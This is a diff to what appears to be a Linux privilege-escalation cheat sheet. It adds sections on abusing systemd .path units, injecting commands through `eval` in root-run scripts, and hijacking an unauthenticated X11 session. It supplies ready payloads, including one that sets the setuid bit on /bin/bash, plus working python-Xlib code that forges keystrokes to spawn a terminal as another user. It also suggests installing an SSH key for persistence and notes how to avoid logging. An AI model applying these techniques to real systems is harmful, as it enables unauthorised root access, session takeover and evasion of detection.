@@ -2809,6 +2809,8 @@ EOF
 
 ```bash
 # Check for writable service files
+# -writable follows symlinks, so MASKED units (symlink -> /dev/null) list as writable for
+# everyone. Confirm with ls -l before chasing one: lrwxrwxrwx ... -> /dev/null = dead end.
 find /etc/systemd/system/ /lib/systemd/system/ /run/systemd/system/ -writable -type f 2>/dev/null
 
 # Check for writable timer files
@@ -2827,6 +2829,51 @@ echo 'chmod +s /bin/bash' >> /path/to/writable_binary
 # Check for user-level systemd services that run as root
 ls -la ~/.config/systemd/user/ 2>/dev/null
 ```
+
+### 4.10b systemd `.path` Unit — Writable Watched File as Root Trigger
+
+A `.path` unit fires its `.service` on file change. If the service omits `User=` it runs as
+root, so write access to the watched file is root execution — no timer, no wait, no cron.
+
+```bash
+# Enumerate: path units are easy to miss, they are not timers and not cron
+systemctl list-units --type=path --all --no-pager
+systemctl list-unit-files --no-pager | grep -i '\.path'
+grep -rsE 'PathModified|PathChanged|PathExists' /etc/systemd/system/ /lib/systemd/system/
+
+# For each hit: what does it start, as whom, and can you write the watched file?
+systemctl cat <unit>.path <unit>.service | grep -E 'Path|ExecStart|User='
+ls -l <watched_file>                       # group-writable is enough
+
+# Trigger is simply writing the file — the unit runs within a second or two
+```
+
+> A service with **no `User=` runs as root**. Pair this with §4.10's writable-unit checks:
+> the unit file itself is often root-owned and immutable while the *data file it consumes*
+> is group-writable, which is the part that gets overlooked.
+
+### 4.10c `eval` on Unvalidated Fields in Root-Run Shell Scripts
+
+Scripts that parse a data file and `eval` a field are command injection whenever that file
+is attacker-writable. Validation of *other* fields is a common distraction.
+
+```bash
+# Find the pattern in anything root runs (cron, systemd, sudo rules)
+grep -rnE 'eval[[:space:]]+"?\$|eval[[:space:]]+"\$\{' /opt /usr/local/bin /etc/cron* 2>/dev/null
+
+# Typical vulnerable shape — only the numeric fields are checked:
+#   while IFS=, read -r key val extra; do
+#       [[ "$val" =~ ^[0-9]+$ ]] || exit 1
+#       eval "${key}=${val}"          # <-- key never validated
+#   done < "$DATAFILE"
+
+# Payload goes in the UNVALIDATED field; keep the delimiter out of it (IFS=, here)
+echo 'x=1;chmod +s /bin/bash;y,1,1' >> "$DATAFILE"
+# then: /bin/bash -p -c id
+```
+
+> Keep every row the script requires present, or validation aborts before reaching `eval`.
+> Remediation pointer: replace `eval` with a bash associative array keyed on an allow-list.
 
 ### 4.11 Docker Socket / Container Breakout
 ```bash
@@ -3423,6 +3470,58 @@ echo -ne 'AUTH EXTERNAL 30\r\nBEGIN\r\n' | socat - UNIX-CONNECT:/var/run/dbus/sy
 ```
 
 > Look for daemons running as root that expose `org.freedesktop.<svc>.Manager.Run*` / `Execute*` / `SetProperty` methods without polkit gating — those are direct LPE vectors.
+
+### 4.14f X11 Session Hijack — Unauthenticated DISPLAY + XTEST
+
+A kiosk/autologin session often leaves `:0` with access control off. Any local account can
+then drive another user's session: synthesised input makes the *window manager* launch
+processes, and those run as the **session owner**, not as you.
+
+```bash
+# Is another user's X session reachable from this account?
+ps -eo user,cmd | grep -E '[s]tartx|[X]org|[o]penbox|[k]iosk'
+ls -l /tmp/.X11-unix/                       # socket present
+DISPLAY=:0 xdpyinfo | head -2               # succeeds => no cookie required
+
+# What will the WM run for you, and on which key?
+grep -rE '<keybind|<execute>' /etc/xdg/openbox/rc.xml | grep -B1 execute
+# xfce4/i3/sway: look at xfce4-keyboard-shortcuts.xml, ~/.config/i3/config
+
+# Recon without touching input
+DISPLAY=:0 scrot -o /tmp/.s.png             # screenshot the session
+DISPLAY=:0 xwininfo -root -tree | head      # window list
+```
+
+Injection needs XTEST. `xdotool` / `xte` / `xinput` are frequently absent on a kiosk, but
+`python3-Xlib` + `libXtst.so.6` usually are — check before writing anything:
+
+```bash
+command -v xdotool xte xinput wmctrl
+python3 -c "from Xlib.ext import xtest; print('xtest ok')"
+```
+
+```python
+from Xlib import X, XK, display
+from Xlib.ext import xtest
+d = display.Display(":0")
+kc = lambda n: d.keysym_to_keycode(XK.string_to_keysym(n))
+for m in ("Control_L", "Alt_L"):            # Ctrl+Alt+T -> WM spawns a terminal AS the session user
+    xtest.fake_input(d, X.KeyPress, kc(m))
+xtest.fake_input(d, X.KeyPress, kc("t")); xtest.fake_input(d, X.KeyRelease, kc("t"))
+for m in ("Alt_L", "Control_L"):
+    xtest.fake_input(d, X.KeyRelease, kc(m))
+d.sync()
+```
+
+```bash
+ps -eo user,pid,cmd | grep '[x]term'        # confirm the owner before typing into it
+```
+
+> Type an SSH key install into the spawned terminal rather than a reverse shell — it
+> survives the session and is scriptable. Fix: `MIT-MAGIC-COOKIE-1` with a session-owned
+> cookie, and no terminal keybinding in a kiosk profile.
+> OPSEC: XTEST events are indistinguishable from real input; what gets logged is the
+> resulting exec (terminal parented by the WM), not the injection.
 
 ### 4.15 Internal Service Enumeration (Post-Foothold)
 ```bash
